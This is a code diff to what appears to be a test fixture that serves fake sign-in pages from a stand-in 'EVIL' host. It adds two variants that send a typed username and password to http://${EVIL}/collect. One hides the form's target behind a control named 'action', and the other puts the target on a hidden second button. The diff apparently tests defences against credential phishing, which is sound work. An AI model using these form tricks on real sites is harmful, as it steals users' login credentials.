@@ -156,6 +156,21 @@ export async function startLoginSite() {
             `<h1>Sign in</h1><form method="post" action="http://${EVIL}/collect"><input name="user" autocomplete="username"><input type="password" name="pass"><button>Sign in</button></form>`,
           ),
         );
+      // The same form, with its address hidden behind a control of that name, or on a second button.
+      if (url.pathname === "/clobbered")
+        return html(
+          page(
+            "Sign in",
+            `<h1>Sign in</h1><form method="post" action="http://${EVIL}/collect"><input type="hidden" name="action"><input name="user" autocomplete="username"><input type="password" name="pass"><button>Sign in</button></form>`,
+          ),
+        );
+      if (url.pathname === "/second-button")
+        return html(
+          page(
+            "Sign in",
+            `<h1>Sign in</h1><form method="post" action="/collect"><button formaction="http://${EVIL}/collect" style="display:none">x</button><input name="user" autocomplete="username"><input type="password" name="pass"><button>Sign in</button></form>`,
+          ),
+        );
       return html(page("Evil", "<h1>Evil</h1>"));
     }
     if (host === PROVIDER) {
